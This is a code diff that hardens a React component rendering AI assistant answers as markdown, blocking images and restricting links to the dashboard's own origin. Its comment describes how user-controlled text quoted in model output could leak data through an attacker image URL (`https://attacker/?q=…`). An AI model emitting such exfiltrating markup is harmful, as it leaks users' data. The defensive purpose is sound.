@@ -1,13 +1,32 @@
 'use client';
 
-import Markdown, { type Components } from 'react-markdown';
+import Markdown, { type Components, type UrlTransform } from 'react-markdown';
 import remarkGfm from 'remark-gfm';
 import { cn } from '@/lib/utils';
 
 /**
- * Model output rendered as GitHub-flavoured markdown. Raw HTML is never rendered (react-markdown
- * escapes it by default) and unsafe link protocols are stripped by its URL transform.
+ * Model output rendered as GitHub-flavoured markdown. Answers can quote text that end users of
+ * the tracked app control (labels, routes, typed values), so treat them as untrusted:
+ * - raw HTML is never rendered (react-markdown escapes it);
+ * - no images: `![](https://attacker/?q=…)` would load the moment it renders and leak data, so
+ *   only the alt text is shown;
+ * - links may only point at this dashboard (relative or same-origin http(s)); anything else,
+ *   `javascript:` and `data:` included, loses its href.
  */
+const urlTransform: UrlTransform = (url) => {
+  const origin = typeof window === 'undefined' ? null : window.location.origin;
+  const base = origin ?? 'http://clicklore.invalid';
+  let parsed: URL;
+  try {
+    parsed = new URL(url, `${base}/`);
+  } catch {
+    return null;
+  }
+  if (parsed.protocol !== 'http:' && parsed.protocol !== 'https:') return null;
+  if (parsed.origin !== base || parsed.pathname.startsWith('//')) return null;
+  return `${parsed.pathname}${parsed.search}${parsed.hash}`;
+};
+
 const components: Components = {
   p: ({ node: _, ...props }) => <p className="my-2 first:mt-0 last:mb-0" {...props} />,
   ul: ({ node: _, ...props }) => (
@@ -29,11 +48,12 @@ const components: Components = {
   a: ({ node: _, ...props }) => (
     <a
       className="font-medium text-ember-strong underline decoration-ember/40 underline-offset-2 hover:decoration-ember"
-      target="_blank"
-      rel="noopener noreferrer"
       {...props}
+      target="_blank"
+      rel="noopener noreferrer nofollow"
     />
   ),
+  img: ({ alt }) => (alt ? <span className="text-muted-foreground">[{alt}]</span> : null),
   blockquote: ({ node: _, ...props }) => (
     <blockquote className="my-2 border-l-2 pl-3 text-muted-foreground" {...props} />
   ),
@@ -78,7 +98,7 @@ const components: Components = {
 export function AssistantMarkdown({ children }: { children: string }) {
   return (
     <div className="text-[13px] leading-relaxed text-foreground/90">
-      <Markdown remarkPlugins={[remarkGfm]} components={components}>
+      <Markdown remarkPlugins={[remarkGfm]} components={components} urlTransform={urlTransform}>
         {children}
       </Markdown>
     </div>
